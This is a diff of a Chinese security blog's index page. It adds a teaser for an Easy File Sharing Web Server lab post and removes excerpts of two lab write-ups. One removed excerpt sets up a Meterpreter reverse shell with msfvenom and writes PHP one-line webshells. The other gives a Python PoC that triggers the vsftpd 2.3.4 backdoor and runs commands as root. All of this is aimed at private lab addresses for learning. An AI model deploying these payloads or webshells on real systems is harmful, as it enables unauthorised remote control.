@@ -181,6 +181,107 @@
         
 
 <div class="post">
+    <a href="/2026/12/06/efss-poc/">
+        <h2 class="post-title">Easy File Sharing Web Server 漏洞复现与分析</h2>
+    </a>
+    <div class="category-and-date">
+        
+        <span class="category">
+            <a href="/categories/%E7%BD%91%E7%BB%9C%E5%AE%89%E5%85%A8/">
+                <span class="icon">
+                    <i class="fa-solid fa-bookmark fa-fw"></i>
+                </span>
+                网络安全
+            </a>
+        </span>
+        
+        <span class="date">
+            <span class="icon">
+                <i class="fa-solid fa-calendar fa-fw"></i>
+            </span>
+            2026/12/6
+        </span>
+        
+        
+    </div>
+    <div class="description">
+        <div class="content" v-pre>
+            
+            <blockquote>
+<p>环境：Kali（VMware，<code>192.168.15.128</code>）→ 靶机 Windows（宿主机，<code>192.168.15.1</code>）上的 Easy File Sharing Web Server。</p>
+</blockquote>
+<hr>
+<h2 id="一、实验环境"><a href="#一、实验环境" class="headerlink" title="一、实验环境"></a>一、实验环境</h2><table>
+<thead>
+<tr>
+<th>角色</th>
+<th>系统</th>
+<th>IP</th>
+<th>说明</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>攻击机</td>
+<td>Kali Linux 2026.2（VMware）</td>
+<td><code>192.168.15.128</code></td>
+<td>与靶机同处 VMnet8（NAT）网段</td>
+</tr>
+<tr>
+<td>靶机</td>
+<td>Windows（VMware 宿主机）</td>
+<td><code>192.168.15.1</code></td>
+<td>EFSS 绑 <code>0.0.0.0:80</code> &#x2F; <code>0.0.0.0:443</code></td>
+</tr>
+<tr>
+<td>服务</td>
+<td>Easy File Sharing Web Server</td>
+<td>端口 <code>80</code>（HTTP）&#x2F; <code>443</code>（SSL）</td>
+<td><code>fsws.exe</code> 文件版本 <strong>6.5.0.0</strong></td>
+</tr>
+</tbody></table>
+<p>靶机侧的确认依据（安装目录 <code>option.ini</code>）：</p>
+<pre><code class="language-ini">[Server]
+Port=80
+SslPort=443
+URL=http://192.168.15.1
+</code></pre>
+<hr>
+            
+        </div>
+    </div>
+    <div class="post-tags">
+        
+        <span class="icon">
+            <i class="fa-solid fa-tags fa-fw"></i>
+        </span>
+        
+        
+        
+        <span class="tag">
+            
+            <a href="/tags/%E6%B8%97%E9%80%8F%E6%B5%8B%E8%AF%95/" style="color: #ff7d73">渗透测试</a>
+        </span>
+        
+        <span class="tag">
+            
+            <a href="/tags/%E6%BC%8F%E6%B4%9E%E5%A4%8D%E7%8E%B0/" style="color: #00bcd4">漏洞复现</a>
+        </span>
+        
+        <span class="tag">
+            
+            <a href="/tags/Easy-File-Sharing/" style="color: #00a596">Easy File Sharing</a>
+        </span>
+        
+        <span class="tag">
+            
+            <a href="/tags/SEH/" style="color: #00bcd4">SEH</a>
+        </span>
+        
+    </div>
+    <a href="/2026/12/06/efss-poc/" class="go-post">阅读全文</a>
+</div>
+
+<div class="post">
     <a href="/2026/12/06/meterpreter-webshell/">
         <h2 class="post-title">Meterpreter 远程控制与一句话木马</h2>
     </a>
@@ -214,226 +315,6 @@
 <h2 id="一、为什么用反向连接"><a href="#一、为什么用反向连接" class="headerlink" title="一、为什么用反向连接"></a>一、为什么用反向连接</h2><p>远程控制分正向和反向。正向是攻击者主动去连被控端，可一旦被控端在 NAT 后面、或者有防火墙挡着，就连不上。</p>
 <p>反向反过来：<strong>被控端主动连攻击者</strong>，攻击机只要有一个能访问的地址和一个监听端口就行。所以实际渗透基本都是用反向连接。</p>
 <p>本实验用的 <code>windows/meterpreter/reverse_tcp</code> 就是这个思路：被控端连上来之后，攻击机再把 Meterpreter 的完整功能模块（stage）传过去。</p>
-<h2 id="二、生成被控端"><a href="#二、生成被控端" class="headerlink" title="二、生成被控端"></a>二、生成被控端</h2><pre><code class="language-bash">msfvenom -p windows/meterpreter/reverse_tcp LHOST=192.168.15.128 LPORT=5000 -f exe -o payload.exe
-</code></pre>
-<p>输出里两个数字值得注意：<code>Payload size: 355 bytes</code> 是 shellcode 本身，<code>Final size of exe file: 7168 bytes</code> 是加上 PE 头之后的成品。</p>
-<p>没加 <code>-e</code> 编码器，输出的是原始载荷——这也解释了后面为什么本地杀软和云沙箱都能直接认出来。</p>
-<h2 id="三、起监听，等它连回来"><a href="#三、起监听，等它连回来" class="headerlink" title="三、起监听，等它连回来"></a>三、起监听，等它连回来</h2><pre><code class="language-text">msfconsole -q
-use exploit/multi/handler
-set payload windows/meterpreter/reverse_tcp
-set lhost 192.168.15.128
-set lport 5000
-exploit
-</code></pre>
-<p>payload、LHOST、LPORT 三处必须和生成时完全一致，否则被控端连过来对不上，会话建不起来。</p>
-<p>看到 <code>Started reverse TCP handler on 192.168.15.128:5000</code> 之后光标停住，这是正常的，它在等被控端。</p>
-<p>把 <code>payload.exe</code> 拷到被控端双击，没有窗口也没有提示（Meterpreter 是静默运行的）。几秒后 Kali 这边会打印：</p>
-<pre><code class="language-text">[*] Meterpreter session 1 opened (192.168.15.128:5000 -&gt; 192.168.15.1:xxxxx)
-</code></pre>
-<p>箭头是”被控端 → 攻击机”，正是反向连接的体现。</p>
-<h2 id="四、拿到会话能做什么"><a href="#四、拿到会话能做什么" class="headerlink" title="四、拿到会话能做什么"></a>四、拿到会话能做什么</h2><p>先进去确认身份和系统信息：</p>
-<pre><code class="language-text">sysinfo
-getuid
-</code></pre>
-<p>结果：</p>
-<table>
-<thead>
-<tr>
-<th>命令</th>
-<th>返回</th>
-</tr>
-</thead>
-<tbody><tr>
-<td><code>sysinfo</code></td>
-<td><code>LAPTOP-MSTGSDSE</code> &#x2F; Windows 11 24H2+ (Build 26300) &#x2F; x64 &#x2F; <code>Meterpreter: x86/windows</code></td>
-</tr>
-<tr>
-<td><code>getuid</code></td>
-<td><code>LAPTOP-MSTGSDSE\ROG</code></td>
-</tr>
-</tbody></table>
-<p><img src="/images/meterpreter/mt-01-sysinfo.png" alt="sysinfo 与 getuid"></p>
-<p>注意 <code>Architecture: x64</code> 和 <code>Meterpreter: x86/windows</code> 同时出现，说明载荷是 32 位的，在 64 位系统上以 WOW64 方式跑。<code>getuid</code> 返回的是普通用户，说明当前没提权。</p>
-<p>再往下 <code>ps</code> 能看进程列表、<code>screenshot</code> 能截桌面、<code>shell</code> 能进系统命令行——远程控制的基本能力就齐了。</p>
-<h2 id="五、扔进沙箱检测"><a href="#五、扔进沙箱检测" class="headerlink" title="五、扔进沙箱检测"></a>五、扔进沙箱检测</h2><p>把 <code>payload.exe</code> 提交到<a target="_blank" rel="noopener" href="https://s.threatbook.com/">微步云沙箱</a>，环境选 Win10(1903 64bit)。结果：</p>
-<table>
-<thead>
-<tr>
-<th>项目</th>
-<th>结果</th>
-</tr>
-</thead>
-<tbody><tr>
-<td>判定</td>
-<td><strong>恶意</strong></td>
-</tr>
-<tr>
-<td>分类 &#x2F; 家族</td>
-<td>木马 &#x2F; Agent</td>
-</tr>
-<tr>
-<td>引擎检出</td>
-<td><strong>11 &#x2F; 28</strong></td>
-</tr>
-<tr>
-<td>文件类型</td>
-<td>PE32 executable (GUI) Intel 80386, 5 sections</td>
-</tr>
-<tr>
-<td>SHA256</td>
-<td><code>f2757df163f473b4a9f10669478e2af2bc68a18aa694728ee5db73f81f82cfbc</code></td>
-</tr>
-<tr>
-<td>MD5</td>
-<td><code>4ac6a69bd0b934bebcc252fb357cb5ce</code></td>
-</tr>
-</tbody></table>
-<p>几个引擎的报毒名直接把载荷来源写脸上了：</p>
-<table>
-<thead>
-<tr>
-<th>引擎</th>
-<th>检出名</th>
-</tr>
-</thead>
-<tbody><tr>
-<td>微软 MSE</td>
-<td><code>Trojan:Win32/Meterpreter.RPZ!MTB</code></td>
-</tr>
-<tr>
-<td>大蜘蛛 Dr.Web</td>
-<td><code>BackDoor.Meterpreter.1462</code></td>
-</tr>
-<tr>
-<td>Avast</td>
-<td><code>Win32:MsfShell-E</code></td>
-</tr>
-<tr>
-<td>卡巴斯基</td>
-<td><code>HEUR:Trojan.Win32.Agent.gen</code></td>
-</tr>
-</tbody></table>
-<p><img src="/images/meterpreter/mt-02-sandbox.png" alt="微步云沙箱报告"></p>
-<p><code>Meterpreter</code>、<code>MsfShell</code> 这两个词直接对应我生成时用的 <code>windows/meterpreter/reverse_tcp</code>。</p>
-<p>还有一个细节：沙箱里回连 <code>192.168.15.128:5000</code> 是<strong>超时失败</strong>的——那是私网地址，沙箱根本到不了。但它照样判恶意，说明判定靠的是静态特征（网络函数导入、内嵌 IP 端口、PE 结构），不是”能不能连上”。</p>
-<p>顺带一提，本机 Windows Defender 也拦了，报 <code>Trojan:Win32/Zusy.NCD!MTB</code>，还顺手给文件加了一条”拒绝执行”的 ACL，导致双击直接报”Windows 无法访问指定设备、路径或文件”。这个坑下面细说。</p>
-<h2 id="六、一句话木马：为什么得写两个"><a href="#六、一句话木马：为什么得写两个" class="headerlink" title="六、一句话木马：为什么得写两个"></a>六、一句话木马：为什么得写两个</h2><p>课件给的一句话木马是 <code>system</code> 型：</p>
-<pre><code class="language-php">&lt;?php system($_REQUEST[&#39;cmd&#39;]);?&gt;
-</code></pre>
-<p>它的原理很直接：把 URL 里 <code>cmd</code> 参数的值交给系统 shell 执行，结果输出到页面。访问 <code>shell.php?cmd=ifconfig</code> 就能看到命令结果。</p>
-<p>但<strong>蚁剑连不上这种木马</strong>。蚁剑的工作方式是把一段 PHP 代码 POST 过去，靠 <code>eval()</code> 执行；而 <code>system()</code> 是把它交给 shell 处理，PHP 代码到了 <code>/bin/sh</code> 手里只会报语法错误。</p>
-<p>所以要准备两个文件：</p>
-<table>
-<thead>
-<tr>
-<th>文件</th>
-<th>内容</th>
-<th>用途</th>
-</tr>
-</thead>
-<tbody><tr>
-<td><code>shell.php</code></td>
-<td><code>&lt;?php system($_REQUEST[&#39;cmd&#39;]);?&gt;</code></td>
-<td>浏览器 <code>?cmd=</code> 直接验证</td>
-</tr>
-<tr>
-<td><code>ant.php</code></td>
-<td><code>&lt;?php @eval($_POST[&#39;ant&#39;]);?&gt;</code></td>
-<td>给蚁剑连，密码是 <code>ant</code></td>
-</tr>
-</tbody></table>
-<h2 id="七、写进去、连上去"><a href="#七、写进去、连上去" class="headerlink" title="七、写进去、连上去"></a>七、写进去、连上去</h2><p>Kali 自带 Apache，根目录是 <code>/var/www/html</code>：</p>
-<pre><code class="language-bash">sudo systemctl start apache2
-
-sudo tee /var/www/html/shell.php &lt;&lt;&#39;EOF&#39;
-&lt;?php system($_REQUEST[&#39;cmd&#39;]);?&gt;
-EOF
-
-sudo tee /var/www/html/ant.php &lt;&lt;&#39;EOF&#39;
-&lt;?php @eval($_POST[&#39;ant&#39;]);?&gt;
-EOF
-</code></pre>
-<p><code>&lt;&lt;&#39;EOF&#39;</code> 的单引号不能省，否则 <code>$</code> 会被 shell 先展开，写进去的内容就变形了。</p>
-<p><img src="/images/meterpreter/mt-03-webshell.png" alt="启动 Apache 并写入木马"></p>
-<p>写完后浏览器验证两条：</p>
-<table>
-<thead>
-<tr>
-<th>访问</th>
-<th>预期</th>
-</tr>
-</thead>
-<tbody><tr>
-<td><code>http://192.168.15.128/shell.php?cmd=ifconfig</code></td>
-<td>返回网卡信息（命令执行成功）</td>
-</tr>
-<tr>
-<td><code>http://192.168.15.128/ant.php</code></td>
-<td>空白页（正常，说明 PHP 解析了）</td>
-</tr>
-</tbody></table>
-<p>然后在蚁剑里加一条数据：</p>
-<table>
-<thead>
-<tr>
-<th>项</th>
-<th>值</th>
-</tr>
-</thead>
-<tbody><tr>
-<td>URL</td>
-<td><code>http://192.168.15.128/ant.php</code></td>
-</tr>
-<tr>
-<td>密码</td>
-<td><code>ant</code></td>
-</tr>
-<tr>
-<td>类型 &#x2F; 编码</td>
-<td>PHP &#x2F; base64</td>
-</tr>
-</tbody></table>
-<p>连上之后文件管理里能看到 <code>/var/www/html</code> 下的全部文件，包括刚写的 <code>ant.php</code>（30 字节）和 <code>shell.php</code>（34 字节），可以直接浏览、编辑、上传下载。</p>
-<p><img src="/images/meterpreter/mt-04-antsword.png" alt="蚁剑文件管理"></p>
-<p>到这一步 Web 层的控制权就拿到手了，和 Meterpreter 那种”整机控制”比，权限低（<code>www-data</code>）但隐蔽得多。</p>
-<h2 id="八、踩的坑"><a href="#八、踩的坑" class="headerlink" title="八、踩的坑"></a>八、踩的坑</h2><table>
-<thead>
-<tr>
-<th>问题</th>
-<th>原因</th>
-<th>解决</th>
-</tr>
-</thead>
-<tbody><tr>
-<td>双击 payload 报”Windows 无法访问指定设备、路径或文件”</td>
-<td>Defender 处置样本时给文件加了 <code>Everyone:(DENY)(X)</code> 拒绝执行 ACL，路径排除项管不到</td>
-<td>管理员执行 <code>icacls &quot;文件&quot; /remove:d Everyone</code></td>
-</tr>
-<tr>
-<td>蚁剑一直连不上，但浏览器访问木马正常</td>
-<td>连的是 system 型木马</td>
-<td>换成 eval 型 <code>ant.php</code>，密码填 <code>ant</code></td>
-</tr>
-<tr>
-<td><code>msfvenom -o /root/payload.exe</code> 报 Permission denied</td>
-<td>当前用户不是 root</td>
-<td>输出到当前目录</td>
-</tr>
-<tr>
-<td>沙箱里回连一直超时</td>
-<td>LHOST 是私网地址</td>
-<td>正常现象，不影响判定</td>
-</tr>
-</tbody></table>
-<h2 id="九、小结"><a href="#九、小结" class="headerlink" title="九、小结"></a>九、小结</h2><p>两条路本质是一回事：<strong>先在目标上放一个能执行代码的东西，再找一条通道把它用起来</strong>。</p>
-<p>Meterpreter 靠的是一个 exe 加一条 TCP 反向连接，权限跟运行它的用户走，能做截屏、传文件、开 shell；一句话木马靠的是一个 php 文件加一次 HTTP 请求，混在正常 Web 流量里，隐蔽但权限通常只有 <code>www-data</code>。</p>
-<p>最有意思的是沙箱那一环：没做任何免杀的原始载荷，本地 Defender 和云端沙箱都一眼认出，报毒名里直接写着 Meterpreter、MsfShell。这也说明特征码检测对公开载荷有多有效，真实攻防里做免杀不是可选项。</p>
-<h2 id="参考"><a href="#参考" class="headerlink" title="参考"></a>参考</h2><ul>
-<li><a target="_blank" rel="noopener" href="https://docs.metasploit.com/docs/using-metasploit/advanced/meterpreter/">Metasploit 文档 - Meterpreter</a></li>
-<li><a target="_blank" rel="noopener" href="https://s.threatbook.com/">微步在线云沙箱</a></li>
-<li><a target="_blank" rel="noopener" href="https://github.com/AntSwordProject/antSword">中国蚁剑 AntSword</a></li>
-</ul>
-
             
         </div>
     </div>
@@ -447,12 +328,12 @@ EOF
         
         <span class="tag">
             
-            <a href="/tags/%E6%B8%97%E9%80%8F%E6%B5%8B%E8%AF%95/" style="color: #00a596">渗透测试</a>
+            <a href="/tags/%E6%B8%97%E9%80%8F%E6%B5%8B%E8%AF%95/" style="color: #00bcd4">渗透测试</a>
         </span>
         
         <span class="tag">
             
-            <a href="/tags/Meterpreter/" style="color: #03a9f4">Meterpreter</a>
+            <a href="/tags/Meterpreter/" style="color: #ffa2c4">Meterpreter</a>
         </span>
         
         <span class="tag">
@@ -462,12 +343,12 @@ EOF
         
         <span class="tag">
             
-            <a href="/tags/%E4%B8%80%E5%8F%A5%E8%AF%9D%E6%9C%A8%E9%A9%AC/" style="color: #ffa2c4">一句话木马</a>
+            <a href="/tags/%E4%B8%80%E5%8F%A5%E8%AF%9D%E6%9C%A8%E9%A9%AC/" style="color: #03a9f4">一句话木马</a>
         </span>
         
         <span class="tag">
             
-            <a href="/tags/%E8%9A%81%E5%89%91/" style="color: #03a9f4">蚁剑</a>
+            <a href="/tags/%E8%9A%81%E5%89%91/" style="color: #00bcd4">蚁剑</a>
         </span>
         
     </div>
@@ -506,241 +387,6 @@ EOF
 </blockquote>
 <h2 id="一、这个漏洞是怎么回事"><a href="#一、这个漏洞是怎么回事" class="headerlink" title="一、这个漏洞是怎么回事"></a>一、这个漏洞是怎么回事</h2><p>2011 年，vsftpd 官方下载服务器被攻破，2.3.4 版本的源码包被换成了带后门的版本。后门的触发条件很简单：<strong>FTP 登录的用户名里带一个笑脸 <code>:)</code></strong>。只要用户名里出现这两个字符，vsftpd 就会以 root 权限在 <strong>6200 端口</strong>启动一个 <code>/bin/sh</code>。</p>
 <p>也就是说，攻击者不用知道任何账号密码，发一个带笑脸的用户名，就能拿到这台机器的 root shell。</p>
-<h2 id="二、后门代码"><a href="#二、后门代码" class="headerlink" title="二、后门代码"></a>二、后门代码</h2><p>后门被插在 <code>str.c</code> 里，核心就是判断用户名里有 <code>:</code> 和 <code>)</code> 两个字符连着出现：</p>
-<pre><code class="language-c">/* str.c 中被插入的代码（简化示意） */
-if (p_str-&gt;p_buf[i] == 0x3a &amp;&amp; p_str-&gt;p_buf[i + 1] == 0x29) {
-    vsf_sysutil_extra();     /* 0x3a = &#39;:&#39;，0x29 = &#39;)&#39;，命中就去开后门 */
-}
-</code></pre>
-<p><code>vsf_sysutil_extra()</code> 里做的是：在 6200 端口监听 → 接受连接 → 把连接接到标准输入输出 → 执行 <code>/bin/sh</code>。因为 vsftpd 本身是 root 跑的，这个 shell 就是 root。</p>
-<h2 id="三、检测思路"><a href="#三、检测思路" class="headerlink" title="三、检测思路"></a>三、检测思路</h2><p>只比 banner 不保险（banner 可以改），所以分三步，三步都对上才判定：</p>
-<table>
-<thead>
-<tr>
-<th>步骤</th>
-<th>做什么</th>
-<th>判据</th>
-</tr>
-</thead>
-<tbody><tr>
-<td>1</td>
-<td>连 21 端口读 banner</td>
-<td>是不是 <code>vsftpd 2.3.4</code></td>
-</tr>
-<tr>
-<td>2</td>
-<td>发 <code>USER anonymous:)</code> + 任意密码</td>
-<td>触发后门</td>
-</tr>
-<tr>
-<td>3</td>
-<td>连 6200 端口执行 <code>id</code></td>
-<td>返回 <code>uid=0(root)</code> 才算确认</td>
-</tr>
-</tbody></table>
-<p>第 3 步是关键：6200 端口能连上不等于有后门，要看到 root 身份才算数。</p>
-<h2 id="四、PoC-源码（sm-py）"><a href="#四、PoC-源码（sm-py）" class="headerlink" title="四、PoC 源码（sm.py）"></a>四、PoC 源码（sm.py）</h2><pre><code class="language-python">#!/usr/bin/env python3
-# -*- coding: utf-8 -*-
-&quot;&quot;&quot;
-vsftpd 2.3.4 笑脸后门检测 PoC  (CVE-2011-2523)
-
-漏洞背景
---------
-2011 年 vsftpd 官方源码包被替换，2.3.4 版本里被植入了一段与 FTP 功能
-无关的代码：只要 FTP 登录的用户名中出现笑脸 “:)”，后门就会以 root
-权限在本机 6200 端口启动一个 /bin/sh。
-
-检测思路（三步）
----------------
-  1) 连接 21 端口，读 banner，看是否为 vsftpd 2.3.4；
-  2) 用带 “:)” 的用户名登录一次，触发后门；
-  3) 连接 6200 端口，执行 id，若返回 root 则证明后门存在。
-
-用法
-----
-  python3 sm.py -t 192.168.15.129
-  python3 sm.py -t 192.168.15.129 --delay 0.3
-  python3 sm.py -t 192.168.15.129 --check-only    # 只做版本识别
-
-退出码
-------
-  0  未发现后门
-  1  检测到后门
-  2  目标不可达 / 端口不可用
-&quot;&quot;&quot;
-
-import argparse
-import socket
-import sys
-import time
-
-SMILEY = &quot;:)&quot;
-BACKDOOR_PORT = 6200
-
-
-def recv_all(sock, timeout=2.0, max_bytes=4096):
-    &quot;&quot;&quot;尽量把 socket 里现有数据读完，超时即返回。&quot;&quot;&quot;
-    sock.settimeout(timeout)
-    data = b&quot;&quot;
-    try:
-        while len(data) &lt; max_bytes:
-            chunk = sock.recv(1024)
-            if not chunk:
-                break
-            data += chunk
-    except (socket.timeout, ConnectionResetError, OSError):
-        pass
-    return data
-
-
-def get_banner(host, port, timeout):
-    &quot;&quot;&quot;第 1 步：读 FTP 服务 banner。&quot;&quot;&quot;
-    with socket.create_connection((host, port), timeout=timeout) as s:
-        return recv_all(s, timeout).decode(&quot;utf-8&quot;, &quot;replace&quot;).strip()
-
-
-def trigger_backdoor(host, port, timeout):
-    &quot;&quot;&quot;第 2 步：用带笑脸的用户名登录，触发后门。&quot;&quot;&quot;
-    with socket.create_connection((host, port), timeout=timeout) as s:
-        recv_all(s, timeout)                       # 220 欢迎信息
-        s.sendall((&quot;USER anonymous%s\r\n&quot; % SMILEY).encode())
-        time.sleep(0.1)
-        recv_all(s, timeout)                       # 331 需要密码
-        s.sendall(b&quot;PASS anypass@123\r\n&quot;)
-        time.sleep(0.1)
-        recv_all(s, timeout)                       # 530 / 230 都无所谓
-
-
-def probe_backdoor(host, timeout, delay, tries=8):
-    &quot;&quot;&quot;第 3 步：连 6200 端口，执行 id 看权限。&quot;&quot;&quot;
-    for _ in range(tries):
-        try:
-            s = socket.create_connection((host, BACKDOOR_PORT), timeout=2)
-        except OSError:
-            time.sleep(delay)
-            continue
-        with s:
-            s.sendall(b&quot;id\n&quot;)
-            time.sleep(0.2)
-            out = recv_all(s, 1.5).decode(&quot;utf-8&quot;, &quot;replace&quot;).strip()
-        return out
-    return None
-
-
-def main():
-    parser = argparse.ArgumentParser(
-        description=&quot;vsftpd 2.3.4 笑脸后门（CVE-2011-2523）检测 PoC&quot;)
-    parser.add_argument(&quot;-t&quot;, &quot;--target&quot;, required=True, help=&quot;目标 IP，如 192.168.15.129&quot;)
-    parser.add_argument(&quot;-p&quot;, &quot;--port&quot;, type=int, default=21, help=&quot;FTP 端口，默认 21&quot;)
-    parser.add_argument(&quot;--timeout&quot;, type=float, default=5.0, help=&quot;连接超时（秒）&quot;)
-    parser.add_argument(&quot;--delay&quot;, type=float, default=0.5, help=&quot;6200 端口重试间隔（秒）&quot;)
-    parser.add_argument(&quot;--check-only&quot;, action=&quot;store_true&quot;, help=&quot;只识别版本，不触发后门&quot;)
-    args = parser.parse_args()
-
-    host = args.target
-    print(&quot;[*] 目标: %s:%d&quot; % (host, args.port))
-
-    # ---------- 第 1 步：版本识别 ----------
-    print(&quot;[1] 读取 FTP 服务 banner ...&quot;)
-    try:
-        banner = get_banner(host, args.port, args.timeout)
-    except OSError as e:
-        print(&quot;[-] 连接失败: %s&quot; % e)
-        return 2
-    print(&quot;    %s&quot; % banner)
-
-    version_hint = &quot;2.3.4&quot; in banner and &quot;vsftpd&quot; in banner.lower()
-    print(&quot;    [+] banner 命中 vsftpd 2.3.4，可能存在笑脸后门&quot;
-          if version_hint else &quot;    [!] banner 不是 vsftpd 2.3.4，继续做实际验证&quot;)
-
-    if args.check_only:
-        return 1 if version_hint else 0
-
-    # ---------- 第 2 步：触发后门 ----------
-    print(&quot;[2] 发送带笑脸的用户名触发后门 (USER anonymous:)) ...&quot;)
-    try:
-        trigger_backdoor(host, args.port, args.timeout)
-        print(&quot;    已发送 USER/PASS，等待后门在 %d 端口监听&quot; % BACKDOOR_PORT)
-    except OSError as e:
-        print(&quot;[-] 触发失败: %s&quot; % e)
-        return 2
-
-    # ---------- 第 3 步：验证后门 ----------
-    print(&quot;[3] 连接 %d 端口并执行 id ...&quot; % BACKDOOR_PORT)
-    time.sleep(args.delay)
-    output = probe_backdoor(host, args.timeout, args.delay)
-
-    if output is None:
-        print(&quot;    [-] %d 端口未响应，未发现后门&quot; % BACKDOOR_PORT)
-        return 0
-    print(&quot;    &quot; + output.replace(&quot;\n&quot;, &quot;\n    &quot;))
-
-    if &quot;uid=0&quot; in output:
-        print(&quot;[+] 存在 vsftpd 2.3.4 笑脸后门（CVE-2011-2523），已获得 root shell&quot;)
-        return 1
-    print(&quot;[?] %d 端口有响应，但未确认是 root shell，请人工核对&quot; % BACKDOOR_PORT)
-    return 0
-
-
-if __name__ == &quot;__main__&quot;:
-    try:
-        sys.stdout.reconfigure(encoding=&quot;utf-8&quot;, errors=&quot;replace&quot;)
-    except AttributeError:
-        pass
-    sys.exit(main())
-</code></pre>
-<p>只用了标准库，不用装第三方包。源码截图分三段：</p>
-<p><img src="/images/smiley/sm-code-1.png" alt="sm.py 源码 1-50 行"></p>
-<p><img src="/images/smiley/sm-code-2.png" alt="sm.py 源码 51-100 行"></p>
-<p><img src="/images/smiley/sm-code-3.png" alt="sm.py 源码 101-150 行"></p>
-<h2 id="五、测试过程"><a href="#五、测试过程" class="headerlink" title="五、测试过程"></a>五、测试过程</h2><h3 id="1-先确认版本"><a href="#1-先确认版本" class="headerlink" title="1. 先确认版本"></a>1. 先确认版本</h3><pre><code class="language-bash">nmap -sV -p 21 192.168.15.129
-</code></pre>
-<p>结果里能看到 <code>21/tcp open ftp vsftpd 2.3.4</code>，版本对得上。</p>
-<p><img src="/images/smiley/sm-nmap.png" alt="nmap 确认靶机版本"></p>
-<h3 id="2-运行-PoC"><a href="#2-运行-PoC" class="headerlink" title="2. 运行 PoC"></a>2. 运行 PoC</h3><pre><code class="language-bash">python3 sm.py -t 192.168.15.129
-</code></pre>
-<p>输出：</p>
-<pre><code class="language-text">[*] 目标: 192.168.15.129:21
-[1] 读取 FTP 服务 banner ...
-    220 (vsFTPd 2.3.4)
-    [+] banner 命中 vsftpd 2.3.4，可能存在笑脸后门
-[2] 发送带笑脸的用户名触发后门 (USER anonymous:)) ...
-    已发送 USER/PASS，等待后门在 6200 端口监听
-[3] 连接 6200 端口并执行 id ...
-    uid=0(root) gid=0(root)
-[+] 存在 vsftpd 2.3.4 笑脸后门（CVE-2011-2523），已获得 root shell
-</code></pre>
-<p>三步都命中：版本是 2.3.4，带笑脸的用户名触发成功，6200 端口返回的是 root 身份，说明后门确实存在。</p>
-<p><img src="/images/smiley/sm-run.png" alt="sm.py 运行结果"></p>
-<h3 id="3-只识别版本（不触发后门）"><a href="#3-只识别版本（不触发后门）" class="headerlink" title="3. 只识别版本（不触发后门）"></a>3. 只识别版本（不触发后门）</h3><pre><code class="language-bash">python3 sm.py -t 192.168.15.129 --check-only
-</code></pre>
-<pre><code class="language-text">[*] 目标: 192.168.15.129:21
-[1] 读取 FTP 服务 banner ...
-    220 (vsFTPd 2.3.4)
-    [+] banner 命中 vsftpd 2.3.4，可能存在笑脸后门
-</code></pre>
-<p>批量看版本时用这个，不会触发 6200 后门。</p>
-<h3 id="4-反向测试：没有-FTP-时不能误报"><a href="#4-反向测试：没有-FTP-时不能误报" class="headerlink" title="4. 反向测试：没有 FTP 时不能误报"></a>4. 反向测试：没有 FTP 时不能误报</h3><pre><code class="language-bash">python3 sm.py -t 192.168.15.131 --timeout 3
-</code></pre>
-<pre><code class="language-text">[*] 目标: 192.168.15.131:21
-[1] 读取 FTP 服务 banner ...
-[-] 连接失败: timed out
-</code></pre>
-<p>21 端口不通就直接报连接失败（退出码 2），不会硬说存在漏洞。</p>
-<h2 id="六、怎么修、怎么防"><a href="#六、怎么修、怎么防" class="headerlink" title="六、怎么修、怎么防"></a>六、怎么修、怎么防</h2><ol>
-<li><strong>升级</strong>：vsftpd 升到 2.3.5 以上（或 3.x），别用带后门的 2.3.4；</li>
-<li><strong>核对来源</strong>：从官网下载，校验签名和哈希，别用来路不明的安装包；</li>
-<li><strong>封端口</strong>：防火墙禁止外部访问 6200，后门开了也连不上；</li>
-<li><strong>排查</strong>：生产环境如果还在用 2.3.4，检查 6200 端口和 vsftpd 进程，必要时重装。</li>
-</ol>
-<h2 id="七、小结"><a href="#七、小结" class="headerlink" title="七、小结"></a>七、小结</h2><p>这次算是第一次自己写“检测工具”，而不是直接跑别人现成的脚本。</p>
-<p>最大的体会是：光看 banner 说明不了什么，必须真的连上去、执行 <code>id</code>、看到 <code>uid=0(root)</code> 才算证据；同时也要测一下不存在的目标，确认不会乱报。这样写出来的脚本才算能用。</p>
-<h2 id="参考"><a href="#参考" class="headerlink" title="参考"></a>参考</h2><ul>
-<li><a target="_blank" rel="noopener" href="https://nvd.nist.gov/vuln/detail/CVE-2011-2523">CVE-2011-2523</a></li>
-<li><a target="_blank" rel="noopener" href="http://scarybeastsecurity.blogspot.com/2011/07/alert-vsftpd-download-backdoored.html">vsftpd 官方下载被植入后门（scarybeastsecurity）</a></li>
-<li><a target="_blank" rel="noopener" href="https://svn.nmap.org/nmap/scripts/ftp-vsftpd-backdoor.nse">Nmap NSE 脚本 ftp-vsftpd-backdoor</a></li>
-</ul>
-
             
         </div>
     </div>
@@ -754,22 +400,22 @@ if __name__ == &quot;__main__&quot;:
         
         <span class="tag">
             
-            <a href="/tags/%E6%B8%97%E9%80%8F%E6%B5%8B%E8%AF%95/" style="color: #ff7d73">渗透测试</a>
+            <a href="/tags/%E6%B8%97%E9%80%8F%E6%B5%8B%E8%AF%95/" style="color: #00bcd4">渗透测试</a>
         </span>
         
         <span class="tag">
             
-            <a href="/tags/%E6%BC%8F%E6%B4%9E%E5%A4%8D%E7%8E%B0/" style="color: #03a9f4">漏洞复现</a>
+            <a href="/tags/%E6%BC%8F%E6%B4%9E%E5%A4%8D%E7%8E%B0/" style="color: #ffa2c4">漏洞复现</a>
         </span>
         
         <span class="tag">
             
-            <a href="/tags/vsftpd/" style="color: #00bcd4">vsftpd</a>
+            <a href="/tags/vsftpd/" style="color: #00a596">vsftpd</a>
         </span>
         
         <span class="tag">
             
-            <a href="/tags/CVE-2011-2523/" style="color: #ff7d73">CVE-2011-2523</a>
+            <a href="/tags/CVE-2011-2523/" style="color: #03a9f4">CVE-2011-2523</a>
         </span>
         
     </div>
@@ -930,7 +576,7 @@ if __name__ == &quot;__main__&quot;:
         
         <span class="tag">
             
-            <a href="/tags/Security/" style="color: #ffa2c4">Security</a>
+            <a href="/tags/Security/" style="color: #00a596">Security</a>
         </span>
         
     </div>
@@ -969,7 +615,7 @@ if __name__ == &quot;__main__&quot;:
         
         <span class="tag">
             
-            <a href="/tags/JavaScript/" style="color: #ff7d73">JavaScript</a>
+            <a href="/tags/JavaScript/" style="color: #00bcd4">JavaScript</a>
         </span>
         
     </div>
@@ -1047,51 +693,11 @@ if __name__ == &quot;__main__&quot;:
         
         <span class="tag">
             
-            <a href="/tags/typescript/" style="color: #00a596">typescript</a>
+            <a href="/tags/typescript/" style="color: #03a9f4">typescript</a>
         </span>
         
     </div>
